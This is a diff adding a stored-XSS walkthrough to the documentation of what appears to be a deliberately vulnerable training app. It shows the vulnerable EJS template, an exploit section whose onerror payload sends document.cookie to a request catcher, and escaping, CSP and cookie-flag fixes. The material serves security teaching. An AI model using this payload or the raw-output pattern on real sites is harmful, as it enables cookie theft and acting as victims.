@@ -36,7 +36,7 @@ Every entry below quotes both versions and explains the difference.
 | 5 | Hidden in plain sight (warm-up) | `warmup-comment` | 1 | [Built](#hidden-in-plain-sight-warmup-comment) |
 | 7 | IDOR on orders | `idor-orders` | 1 | [Built](#order-mix-up-idor-orders) |
 | 8 | SQL injection in search | `sqli-search` | 2 | [Built](#search-party-sqli-search) |
-| 9 | Stored XSS in reviews | `xss-stored` | 2 | Not built yet |
+| 9 | Stored XSS in reviews | `xss-stored` | 2 | [Built](#review-bomb-xss-stored) |
 | 10 | DOM XSS in search highlighting | `xss-dom` | 3 | Not built yet |
 | 11 | Avatar upload bypass | `upload-avatar` | 3 | Not built yet |
 | 12 | JWT none algorithm | `jwt-none` | 2 | Not built yet |
@@ -556,3 +556,161 @@ but if a different bug ever appeared, it wouldn't hand out a map.
 - **If it was exploited,** assume the whole database was read: rotate secrets
   stored there, force password resets if hashes were exposed, and check your
   breach-notification duties.
+
+---
+
+## Review bomb (`xss-stored`)
+
+**Category:** Cross-site scripting · **Difficulty:** 2 ·
+**OWASP Top 10:** A03 Injection · **CWE-79:** Improper Neutralization of Input During Web Page Generation
+
+### 1. The bug in one sentence
+
+Review text is put into the product page as raw HTML, so a review can contain
+a script that runs in the browser of everyone who reads it, including the admin.
+
+### 2. Where it is
+
+- `src/views/products/show.ejs`: the review list
+- `src/routes/products.js`: `renderProductPage()`, which decides the mode and sets the CSP header
+
+### 3. The vulnerable code
+
+```ejs
+<% if (rawReviewHtml) { %>
+  <%# VULNERABLE %>
+  <div class="review-body"><%- review.body %></div>
+```
+
+The problem is one character: **`<%-`** instead of **`<%=`**.
+
+- `<%=` **escapes** the value: `<` becomes `&lt;`, `"` becomes `&#34;`, and so
+  on. The browser draws those as characters.
+- `<%-` copies the value in **as it is**. The browser can't tell the
+  difference between HTML the developer wrote and HTML a user wrote. It's all
+  just HTML in the page, so it builds real elements from it and runs any
+  scripts.
+
+The review is saved in the database exactly as typed (in both modes), so the
+script is **stored**. It runs again every time anyone opens the page, not just
+once for the person who wrote it.
+
+### 4. Why it happens
+
+- **Wanting formatting.** "Let reviewers use bold and links" leads to raw
+  output (`<%-`, Jinja's `| safe`, React's `dangerouslySetInnerHTML`, Vue's
+  `v-html`) without a proper sanitiser.
+- **Trusting stored data.** Developers check input at the form, then treat
+  anything that came out of their own database as safe. But the database just
+  holds whatever users sent.
+- **Data travelling between features.** Content saved by one feature (an
+  import, an API, a mobile app) gets shown by another whose author assumed it
+  was already clean.
+- **Home-made filters.** Removing `<script>` doesn't help: HTML has dozens of
+  ways to run code, such as `<img onerror>`, `<svg onload>`, `<iframe srcdoc>` and
+  `<a href="javascript:...">`.
+
+### 5. How it's exploited
+
+<details>
+<summary>Spoiler: the exploit</summary>
+
+1. Start the bot in a second terminal: `npm run bot`.
+2. Log in as alice and open any product.
+3. Check the bug: post a review containing `<b>hello</b>`. In vulnerable
+   mode it shows in **bold**, so HTML is being interpreted.
+4. A `<script>` tag inserted this way works too, but `<img>` with an error handler
+   is the classic payload, because it runs as soon as the browser fails to load the image:
+
+   ```html
+   <img src=x onerror="fetch('/catcher/stolen?c='+encodeURIComponent(document.cookie))">
+   ```
+
+   - `src=x` is an image that doesn't exist, so the browser fires `onerror`.
+   - `document.cookie` holds every cookie that page JavaScript is allowed to read.
+   - `fetch('/catcher/...')` sends them to the request catcher. It's on our own
+     site, so no cross-site rules get in the way, and it's the only place the bot can reach.
+5. Post it. The app tells the bot to read the new review. About 5 seconds
+   later, open `/catcher`: there's a request from **HeadlessChrome** whose
+   query is `c=flag%3DCOBWEB%7B...%7D`.
+6. URL-decode it (Burp Decoder, or just read it: `%3D` is `=`, `%7B` and `%7D`
+   are `{` and `}`) and submit the flag.
+
+**Notice what you don't get:** the admin's `session` cookie. It's
+`HttpOnly`, so `document.cookie` leaves it out. Your script still runs *as*
+the admin, though. It could `fetch('/admin')` and send the page contents to
+the catcher, because the browser attaches the session cookie to those requests
+automatically. HttpOnly stops the token being *stolen*, not being *used*.
+
+</details>
+
+### 6. Impact
+
+What an attacker's script can do in the victim's browser, on the real site:
+
+- **Steal readable cookies and tokens**, including anything kept in `localStorage`.
+- **Act as the victim**: post, buy, change their email or password,
+  using the victim's own logged-in session.
+- **Read anything the victim can see**: account pages, messages, admin panels.
+- **Show fake content**: a fake "session expired, log in again" form on the
+  real domain, which collects passwords.
+- **Spread**: the 2005 Samy worm put itself on the profile of everyone who viewed
+  an infected MySpace profile, and reached over a million accounts in about a day.
+  A 2014 stored XSS in TweetDeck made tweets retweet themselves.
+
+Stored XSS is usually rated higher than reflected XSS, because victims don't
+have to click anything, and it's critical when it reaches admins.
+
+### 7. The fix
+
+```ejs
+<% } else { %>
+  <%# SECURE %>
+  <p class="review-body"><%= review.body %></p>
+<% } %>
+```
+
+```js
+// src/routes/products.js, secure mode only
+res.set('Content-Security-Policy', "script-src 'self'; object-src 'none'; base-uri 'none'");
+```
+
+Two layers, each of which would stop this attack on its own:
+
+1. **Output escaping (the real fix).** `<%=` turns the review into text.
+   `<img src=x onerror=...>` arrives at the browser as
+   `&lt;img src=x onerror=&#34;...&#34;&gt;`, which is drawn on screen as
+   characters. No element is created, so there's no `onerror` to fire.
+2. **Content Security Policy (defence in depth).** This header tells the
+   browser to run **only script files loaded from our own origin**.
+   Inline `<script>` blocks and inline event handlers like `onerror="..."` are
+   refused. So even if escaping were ever forgotten somewhere, the injected
+   script still wouldn't run. Our own pages have no inline scripts, which is what makes this policy possible.
+
+**Why escape on output rather than clean the input?** The same text can end
+up in HTML, in a JavaScript string, in a URL, in JSON or in a CSV, and each
+needs *different* escaping. Storing it unchanged and escaping it for wherever
+it's shown, at the moment it's shown, is the only way to get every case right.
+
+### 8. Fixing it in production
+
+- **Use a framework that escapes by default, and keep it on.** EJS `<%=`,
+  React's `{value}`, Jinja's `{{ value }}`. Treat every raw-output feature
+  (`<%-`, `| safe`, `dangerouslySetInnerHTML`, `v-html`, `innerHTML`) as
+  something that needs a code review, and search for them.
+- **If you must allow some HTML, sanitise it** with a well-maintained
+  library such as DOMPurify (browser or Node) or sanitize-html, configured with
+  a small allowlist of tags and attributes. Never write your own filter.
+  Markdown is often a simpler alternative, as long as the renderer escapes raw HTML.
+- **Deploy a strict CSP.** Start with `script-src 'self'` (or nonces or hashes
+  for the few inline scripts you need), `object-src 'none'` and
+  `base-uri 'none'`. Use `Content-Security-Policy-Report-Only` first to find
+  what would break.
+- **Mark session cookies `HttpOnly`** (and `Secure`, and `SameSite`), so XSS
+  can't steal them, as you saw here.
+- **Escape for the right context.** HTML text, HTML attributes, JavaScript
+  strings and URLs each have different rules. Putting user data inside a
+  `<script>` block or an `onclick` attribute is dangerous even with HTML escaping.
+- **Test for it.** Put a harmless marker like `"><b>x</b>` in every field
+  and check where it appears unescaped. Burp Scanner and DOM Invader help, and
+  Semgrep has rules for raw template output.
